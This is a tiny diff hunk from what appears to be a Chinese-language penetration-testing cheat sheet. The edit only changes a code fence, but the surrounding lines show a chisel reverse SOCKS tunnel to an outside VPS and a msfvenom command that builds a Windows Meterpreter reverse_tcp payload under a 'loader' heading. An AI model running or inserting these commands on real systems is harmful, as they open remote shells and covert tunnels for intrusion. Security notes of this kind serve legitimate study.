@@ -259,7 +259,7 @@ chisel client vps:8080 R:1080:socks
 
 ### 加载器
 
-```
+```text
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=x LPORT=x -f csharp
 ```
 
